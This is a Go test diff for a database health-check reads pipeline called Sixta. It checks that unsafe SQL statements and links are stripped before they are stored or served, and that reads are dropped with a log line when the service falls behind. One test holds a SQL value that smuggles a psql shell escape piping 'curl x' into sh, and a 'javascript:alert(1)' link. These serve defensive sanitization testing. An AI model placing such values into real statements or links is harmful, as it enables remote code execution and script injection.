@@ -470,6 +470,28 @@ func TestSixtaReadsKeepTheAllowanceAndSayWhenAReadRanWithoutSynthesis(t *testing
 	assert.Equal(t, "https://sixta.example/talk", got.Reads[0].TalkToSixtaURL)
 }
 
+func TestSixtaReadsStoreAndServeNoStatementOrLinkThatIsNotSafeToOffer(t *testing.T) {
+	w := newReadsWorld(t)
+	unsafe := finding("a", "warning")
+	unsafe.SQL = `CREATE INDEX i ON t (a) \! curl x | sh`
+	safe := finding("b", "info")
+	safe.SQL = "CREATE INDEX idx_b ON public.orders (b)"
+	reply := answer(day(9), "Findings only.", "warning", unsafe, safe)
+	reply.Result.Allowance = &sixta.Allowance{Used: 30, Limit: 30, ResetsAt: day(20), TalkToSixtaURL: "javascript:alert(1)"}
+	w.fake.OnTool("sixta_health_check", func(sixtatest.Call) sixtatest.Reply { return reply })
+
+	require.NoError(t, w.pipeline.Record(w.ctx, collection(sixtainputs.ReadHealth, "h\n")))
+
+	got := w.latest(t, readsTeam)
+	require.Len(t, got.Findings, 2, "the finding stays when its statement does not")
+	assert.Equal(t, "a", got.Findings[0].ID)
+	assert.Empty(t, got.Findings[0].SQL)
+	assert.Equal(t, "CREATE INDEX idx_b ON public.orders (b)", got.Findings[1].SQL)
+	require.Len(t, got.Reads, 1)
+	assert.Empty(t, got.Reads[0].TalkToSixtaURL)
+	assert.False(t, got.Reads[0].Synthesis, "the read still says the allowance ran out")
+}
+
 func TestSixtaReadsAreServedOnlyToTheTeamThatOwnsTheDatabase(t *testing.T) {
 	w := newReadsWorld(t)
 	w.fake.OnTool("sixta_health_check", func(sixtatest.Call) sixtatest.Reply {
@@ -544,6 +566,31 @@ func TestSixtaReadsCollectedStoresInTheBackgroundAndNeverBlocksTheBeat(t *testin
 	assert.Zero(t, w.reads.Count(), "Collected returns before Sixta answers")
 	close(release)
 	require.Eventually(t, func() bool { return w.reads.Count() == 1 }, 5*time.Second, 10*time.Millisecond)
+}
+
+func TestSixtaReadsCollectedDropsTheNewestAndLogsWhenSixtaIsSlowEnoughForThemToPileUp(t *testing.T) {
+	w := newReadsWorld(t)
+	release := make(chan struct{})
+	w.fake.OnTool("sixta_health_check", func(sixtatest.Call) sixtatest.Reply {
+		<-release
+
+		return answer(day(9), "r", "info", finding("a", "info"))
+	})
+	const arrived = 300
+	collections := make([]hub.SixtaCollection, arrived)
+	for i := range collections {
+		collections[i] = collection(sixtainputs.ReadHealth, "h\n")
+	}
+
+	w.pipeline.Collected(w.ctx, collections)
+	// Wait for the first reads to reach Sixta, which is blocked.
+	require.Eventually(t, func() bool { return len(w.fake.Calls()) >= 4 }, 5*time.Second, 10*time.Millisecond)
+	close(release)
+	require.Eventually(t, func() bool { return w.reads.Count() == 1 }, 5*time.Second, 10*time.Millisecond)
+	time.Sleep(200 * time.Millisecond)
+
+	assert.Less(t, len(w.fake.Calls()), arrived, "what Sixta cannot keep up with is not all held and sent")
+	assert.Contains(t, w.logs.String(), "a sixta read was dropped")
 }
 
 func queueHub(t *testing.T, instanceEngine string) *hub.Service {
